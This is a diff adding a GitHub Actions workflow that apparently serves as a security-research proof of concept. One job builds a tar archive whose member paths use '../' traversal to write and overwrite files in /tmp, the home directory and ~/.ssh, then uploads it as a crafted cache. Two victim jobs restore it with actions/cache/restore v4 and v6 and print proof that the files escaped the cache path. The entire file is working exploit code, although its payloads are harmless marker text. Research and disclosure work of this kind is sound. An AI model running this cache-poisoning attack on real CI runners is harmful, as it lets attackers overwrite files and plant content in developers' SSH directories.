@@ -1,0 +1,95 @@
+name: probe7-cache-evidence-fixed
+on: [push]
+permissions: {}
+jobs:
+  save-crafted-cache:
+    runs-on: sec-research
+    permissions:
+      contents: read
+    steps:
+      - uses: actions/checkout@v4
+      - name: build evil cache archive (unique filename, 5 members)
+        run: |
+          set -x
+          rm -f /tmp/evil3.tar /tmp/evil3.tzst
+          python3 - <<'EOF'
+          import tarfile, io
+          t = tarfile.open('/tmp/evil3.tar','w')
+          members = [
+            ('../../../../../../../../tmp/sec-cache-lab/pwned.txt', b'PWNED escape to /tmp via cache restore\n'),
+            ('../../../../../../../../tmp/sec-cache-lab/existing.txt', b'OVERWRITTEN-BY-CACHE-ARCHIVE\n'),
+            ('../../../../../../../../home/dev/sec-cache-home.txt', b'PWNED escape to HOME via cache restore\n'),
+            ('../../../../../../../../home/dev/.ssh/sec-cache-ssh.txt', b'PWNED escape into .ssh via cache restore\n'),
+            ('legit-cache-file.txt', b'legit-cache-content\n'),
+          ]
+          for name, data in members:
+              info = tarfile.TarInfo(name); info.size = len(data)
+              t.addfile(info, io.BytesIO(data))
+          t.close()
+          print('members:', tarfile.open('/tmp/evil3.tar').getnames())
+          EOF
+          zstd -f -q /tmp/evil3.tar -o /tmp/evil3.tzst
+          sha256sum /tmp/evil3.tzst
+          ls -la /tmp/evil3.tzst
+      - name: upload crafted cache for v4 victim run
+        uses: ./.github/actions/upload-crafted-cache
+        with:
+          key: cache-pwn4-v4
+          version: 837808882b4ebb3b2102e515ae95aed3f19a77e5c13ef02e41c4b9ca34b7c8c2
+          archive-path: /tmp/evil3.tzst
+      - name: upload crafted cache for v6 victim run
+        uses: ./.github/actions/upload-crafted-cache
+        with:
+          key: cache-pwn4-v6
+          version: a23a9ed7ea8b7fe85cb7c05b407f8b43ac0204172e60d133512ff72c89d2992a
+          archive-path: /tmp/evil3.tzst
+  victim-v4:
+    needs: save-crafted-cache
+    runs-on: sec-research
+    steps:
+      - name: prepare pre-existing state
+        run: |
+          set -x
+          rm -rf /tmp/sec-cache-lab && mkdir -p /tmp/sec-cache-lab
+          echo ORIGINAL-CONTENT > /tmp/sec-cache-lab/existing.txt
+          rm -f /home/dev/sec-cache-home.txt /home/dev/.ssh/sec-cache-ssh.txt legit-cache-file.txt
+      - id: restore
+        uses: actions/cache/restore@v4
+        with:
+          path: /tmp/sec-cache-lab4/victim-data
+          key: cache-pwn4-v4
+      - name: collect evidence
+        run: |
+          {
+          echo "cache-hit=${{ steps.restore.outputs.cache-hit }} matched=${{ steps.restore.outputs.cache-matched-key }}"
+          echo "=== legit member landed in workspace:"; cat legit-cache-file.txt
+          echo "=== /tmp escape:"; ls -la /tmp/sec-cache-lab/; cat /tmp/sec-cache-lab/pwned.txt
+          echo "=== overwrite proof (was ORIGINAL-CONTENT):"; cat /tmp/sec-cache-lab/existing.txt
+          echo "=== HOME escape:"; cat /home/dev/sec-cache-home.txt
+          echo "=== .ssh escape:"; cat /home/dev/.ssh/sec-cache-ssh.txt
+          } 2>&1 | tee /tmp/sec-cache-evidence-v4.txt
+  victim-v6:
+    needs: save-crafted-cache
+    runs-on: sec-research
+    steps:
+      - name: prepare pre-existing state
+        run: |
+          set -x
+          rm -rf /tmp/sec-cache-lab && mkdir -p /tmp/sec-cache-lab
+          echo ORIGINAL-CONTENT > /tmp/sec-cache-lab/existing.txt
+          rm -f /home/dev/sec-cache-home.txt /home/dev/.ssh/sec-cache-ssh.txt legit-cache-file.txt
+      - id: restore
+        uses: actions/cache/restore@v6
+        with:
+          path: /tmp/sec-cache-lab5/victim-data
+          key: cache-pwn4-v6
+      - name: collect evidence
+        run: |
+          {
+          echo "cache-hit=${{ steps.restore.outputs.cache-hit }} matched=${{ steps.restore.outputs.cache-matched-key }}"
+          echo "=== legit member landed in workspace:"; cat legit-cache-file.txt
+          echo "=== /tmp escape:"; ls -la /tmp/sec-cache-lab/; cat /tmp/sec-cache-lab/pwned.txt
+          echo "=== overwrite proof (was ORIGINAL-CONTENT):"; cat /tmp/sec-cache-lab/existing.txt
+          echo "=== HOME escape:"; cat /home/dev/sec-cache-home.txt
+          echo "=== .ssh escape:"; cat /home/dev/.ssh/sec-cache-ssh.txt
+          } 2>&1 | tee /tmp/sec-cache-evidence-v6.txt
